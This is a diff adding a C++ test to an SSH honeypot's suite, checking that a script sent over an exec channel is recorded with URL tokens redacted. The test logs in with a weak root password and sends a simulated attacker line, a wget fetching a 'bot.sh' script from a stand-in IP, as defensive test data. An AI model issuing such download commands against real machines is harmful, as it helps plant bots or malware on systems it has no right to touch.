@@ -774,6 +774,27 @@ TEST(SshServer, ExecRequestIsAnsweredAndRecorded) {
     EXPECT_TRUE(ends.front().detail.contains("agent_reason"));
 }
 
+// The script an exec request carries on stdin is recorded, and a token
+// in a URL inside it is redacted exactly as in the command itself.
+TEST(SshServer, ExecStdinIsRecordedWithUrlsRedacted) {
+    Honeypot honeypot;
+    {
+        Client client(honeypot.port());
+        ASSERT_TRUE(client.connect());
+        ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("root", "123456"));
+        ASSERT_TRUE(client.open_session_channel());
+        ASSERT_TRUE(client.request_exec("sh"));
+        client.write("wget http://198.51.100.9/bot.sh?token=SECRETTOKEN123\n");
+        (void)client.read_for(1000ms);
+    }
+
+    const auto commands = Honeypot::of_type(honeypot.events(), EventType::SshCommand);
+    ASSERT_FALSE(commands.empty());
+    const std::string recorded = commands.front().detail.at("stdin").get<std::string>();
+    EXPECT_EQ(std::string::npos, recorded.find("SECRETTOKEN123")) << recorded;
+    EXPECT_NE(std::string::npos, recorded.find("[redacted]")) << recorded;
+}
+
 TEST(SshServer, SessionEndCarriesAClassification) {
     Honeypot honeypot;
     {
